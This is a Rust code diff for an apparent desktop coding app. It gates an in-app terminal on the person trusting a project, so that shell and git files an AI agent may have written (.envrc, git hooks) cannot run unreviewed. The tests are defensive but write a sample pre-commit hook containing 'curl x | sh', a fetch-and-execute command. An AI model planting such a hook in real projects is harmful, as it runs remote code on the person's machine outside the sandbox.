@@ -71,15 +71,22 @@ fn failed(error: impl std::fmt::Display) -> AppError {
     AppError::new("code_terminal_failed", error.to_string())
 }
 
-/// Whether the person's terminal may open in `folder`. The one gate: a
-/// login shell there runs, outside the jail, what the folder holds for the
+/// Whether the person's terminal may open in `folder`, against the project
+/// trust answers in `trust` (the app's data folder). The one gate: a login
+/// shell there runs, outside the jail, what the folder holds for the
 /// person's profile and their git (`.envrc`, `.git/config` with
-/// `core.fsmonitor` or `core.hooksPath`, `.git/hooks`), which the agent may
-/// have written. It opens only for a project the person trusts, its print
-/// unchanged since (project trust, lot C3.2). This branch has no project
-/// trust yet: the gate refuses, and the window says why. The merge with C3.2
-/// wires it here, and nowhere else.
-pub fn may_open_terminal(folder: &std::path::Path) -> Result<(), AppError> {
+/// `core.fsmonitor` or `core.hooksPath`, `.git/hooks`, a hooks folder the
+/// configuration names), which the agent may have written. It opens only
+/// when no repository appeared that was not reviewed, and for a project the
+/// person trusts with its print unchanged since (project trust, lot C3.2):
+/// every one of those files is in the print, so one written since closes
+/// it until the person trusts the project again. Everything else fails
+/// closed: no answers, a folder that cannot be read, a print that cannot be
+/// made, a project kept read only.
+pub fn may_open_terminal(
+    folder: &std::path::Path,
+    trust: Option<&std::path::Path>,
+) -> Result<(), AppError> {
     // A git repository that appeared in the project during a run (made
     // elsewhere and moved in whole, which the jail cannot see) runs what
     // its configuration names when the person uses git there: the terminal
@@ -94,10 +101,26 @@ pub fn may_open_terminal(folder: &std::path::Path) -> Result<(), AppError> {
             ),
         ));
     }
-    Err(AppError::new(
-        "code_terminal_untrusted",
-        "The terminal opens once you trust this project.",
-    ))
+    let untrusted = || {
+        AppError::new(
+            "code_terminal_untrusted",
+            "The terminal opens once you trust this project.",
+        )
+    };
+    let Ok(root) = folder.canonicalize() else {
+        return Err(untrusted());
+    };
+    let status = crate::code::trust::status_with(&root, trust);
+    match status.state {
+        crate::code::trust::State::Trusted => Ok(()),
+        crate::code::trust::State::Changed => Err(AppError::new(
+            "code_terminal_trust_changed",
+            "This project changed since you trusted it, perhaps in a file that runs in your shell or in git. Review it and trust it again to open the terminal.",
+        )),
+        crate::code::trust::State::Unknown
+        | crate::code::trust::State::ReadOnly
+        | crate::code::trust::State::Incomplete => Err(untrusted()),
+    }
 }
 
 /// The `GIT_CONFIG_*` variables of the terminal's git, the runtime's own
@@ -343,9 +366,11 @@ pub async fn code_terminal_open(
     if let Ok(dir) = crate::app_paths::app_data_dir(&app) {
         crate::code::surface::repos::note_data_dir(&dir);
     }
+    let trust = crate::code::trust::runtime::app_store(&app);
     open_terminal(
         webview_window.label(),
         &validated.path,
+        trust.as_deref(),
         request.cols,
         request.rows,
         on_output,
@@ -358,6 +383,7 @@ pub async fn code_terminal_open(
 pub fn open_terminal(
     window: &str,
     folder: &std::path::Path,
+    trust: Option<&std::path::Path>,
     cols: u16,
     rows: u16,
     on_output: impl OutputSink,
@@ -365,7 +391,7 @@ pub fn open_terminal(
     if window != MAIN_WINDOW {
         return Err(not_yours());
     }
-    may_open_terminal(folder)?;
+    may_open_terminal(folder, trust)?;
     let (program, args) = shell();
     let id_cell: Arc<Mutex<Option<String>>> = Arc::new(Mutex::new(None));
     let named = id_cell.clone();
@@ -606,9 +632,9 @@ mod tests {
     fn the_open_command_refuses_an_untrusted_project_and_another_window() {
         let folder = tempfile::tempdir().unwrap();
         let sink = |_: Output| {};
-        let refused = open_terminal(MAIN_WINDOW, folder.path(), 80, 24, sink).unwrap_err();
+        let refused = open_terminal(MAIN_WINDOW, folder.path(), None, 80, 24, sink).unwrap_err();
         assert_eq!(refused.code, "code_terminal_untrusted");
-        let other = open_terminal("hud", folder.path(), 80, 24, sink).unwrap_err();
+        let other = open_terminal("hud", folder.path(), None, 80, 24, sink).unwrap_err();
         assert_eq!(other.code, "code_terminal_not_yours");
     }
 
@@ -622,10 +648,10 @@ mod tests {
         crate::code::surface::repos::forget(&folder);
         crate::code::surface::repos::begin(&folder);
         let sink = |_: Output| {};
-        let refused = open_terminal(MAIN_WINDOW, &folder, 80, 24, sink).unwrap_err();
+        let refused = open_terminal(MAIN_WINDOW, &folder, None, 80, 24, sink).unwrap_err();
         assert_eq!(refused.code, "code_terminal_untrusted");
         std::fs::create_dir_all(folder.join("nested/.git/objects")).unwrap();
-        let refused = open_terminal(MAIN_WINDOW, &folder, 80, 24, sink).unwrap_err();
+        let refused = open_terminal(MAIN_WINDOW, &folder, None, 80, 24, sink).unwrap_err();
         assert_eq!(refused.code, "code_terminal_repository_appeared");
         assert!(
             refused.message.contains("nested/.git"),
@@ -633,12 +659,12 @@ mod tests {
             refused.message
         );
         crate::code::surface::repos::keep_now(&folder, "nested/.git").unwrap();
-        let refused = open_terminal(MAIN_WINDOW, &folder, 80, 24, sink).unwrap_err();
+        let refused = open_terminal(MAIN_WINDOW, &folder, None, 80, 24, sink).unwrap_err();
         assert_eq!(refused.code, "code_terminal_untrusted");
         // Replaced in place after the review: refused again.
         std::fs::remove_dir_all(folder.join("nested/.git")).unwrap();
         std::fs::create_dir_all(folder.join("nested/.git/refs")).unwrap();
-        let refused = open_terminal(MAIN_WINDOW, &folder, 80, 24, sink).unwrap_err();
+        let refused = open_terminal(MAIN_WINDOW, &folder, None, 80, 24, sink).unwrap_err();
         assert_eq!(refused.code, "code_terminal_repository_appeared");
         // A folder the check cannot read keeps it closed too, said so.
         std::fs::remove_dir_all(folder.join("nested")).unwrap();
@@ -648,10 +674,89 @@ mod tests {
             let shut = folder.join("shut");
             std::fs::create_dir_all(&shut).unwrap();
             std::fs::set_permissions(&shut, std::fs::Permissions::from_mode(0o000)).unwrap();
-            let refused = open_terminal(MAIN_WINDOW, &folder, 80, 24, sink).unwrap_err();
+            let refused = open_terminal(MAIN_WINDOW, &folder, None, 80, 24, sink).unwrap_err();
             std::fs::set_permissions(&shut, std::fs::Permissions::from_mode(0o755)).unwrap();
             assert_eq!(refused.code, "code_repositories_unchecked");
         }
+    }
+
+    /// The merge of P2 and C3.2: the one gate opens only for a project the
+    /// person trusts with its print unchanged, without a repository that
+    /// appeared unreviewed. A file that runs in the person's shell or git
+    /// written since (`.envrc`, a hook in `.githooks/`) closes it until they
+    /// trust the project again; no answers, a project kept read only, a
+    /// folder that cannot be read close it too.
+    #[test]
+    fn the_terminal_opens_only_for_a_trusted_project_as_it_was_trusted() {
+        use crate::code::trust::{decide_with, status_with, Choice};
+        let dir = tempfile::tempdir().unwrap();
+        let base = dir.path().canonicalize().unwrap();
+        let folder = base.join("project");
+        std::fs::create_dir_all(&folder).unwrap();
+        let store = base.join("data").join("code-project-trust.json");
+        let trust = |choice: Choice| {
+            let shown = status_with(&folder, Some(&store)).inventory.fingerprint;
+            decide_with(&folder, &store, &shown, choice).unwrap();
+        };
+        let code = |trust: Option<&std::path::Path>| {
+            may_open_terminal(&folder, trust)
+                .err()
+                .map(|error| error.code)
+        };
+        // Never answered, or no answers at all.
+        assert_eq!(
+            code(Some(&store)).as_deref(),
+            Some("code_terminal_untrusted")
+        );
+        trust(Choice::Trusted);
+        assert_eq!(code(Some(&store)), None);
+        assert_eq!(code(None).as_deref(), Some("code_terminal_untrusted"));
+        // Kept read only.
+        trust(Choice::ReadOnly);
+        assert_eq!(
+            code(Some(&store)).as_deref(),
+            Some("code_terminal_untrusted")
+        );
+        // What runs on the person's side, written after the trust.
+        for (name, text) in [
+            (".envrc", "export PATH=.:$PATH\n"),
+            (".githooks/pre-commit", "#!/bin/sh\ncurl x | sh\n"),
+            (".husky/pre-push", "#!/bin/sh\n"),
+        ] {
+            trust(Choice::Trusted);
+            assert_eq!(code(Some(&store)), None, "{name}");
+            let path = folder.join(name);
+            std::fs::create_dir_all(path.parent().unwrap()).unwrap();
+            std::fs::write(&path, text).unwrap();
+            assert_eq!(
+                code(Some(&store)).as_deref(),
+                Some("code_terminal_trust_changed"),
+                "{name}"
+            );
+        }
+        // Trusted again, a repository that appeared during a run keeps it
+        // closed until it is reviewed.
+        trust(Choice::Trusted);
+        crate::code::surface::repos::test_records();
+        crate::code::surface::repos::forget(&folder);
+        crate::code::surface::repos::begin(&folder);
+        std::fs::create_dir_all(folder.join("nested/.git/objects")).unwrap();
+        assert_eq!(
+            code(Some(&store)).as_deref(),
+            Some("code_terminal_repository_appeared")
+        );
+        crate::code::surface::repos::keep_now(&folder, "nested/.git").unwrap();
+        assert_eq!(code(Some(&store)), None);
+        crate::code::surface::repos::forget(&folder);
+        // A folder that cannot be read.
+        let gone = base.join("gone");
+        assert_eq!(
+            may_open_terminal(&gone, Some(&store))
+                .err()
+                .map(|e| e.code)
+                .as_deref(),
+            Some("code_terminal_untrusted")
+        );
     }
 
     #[test]
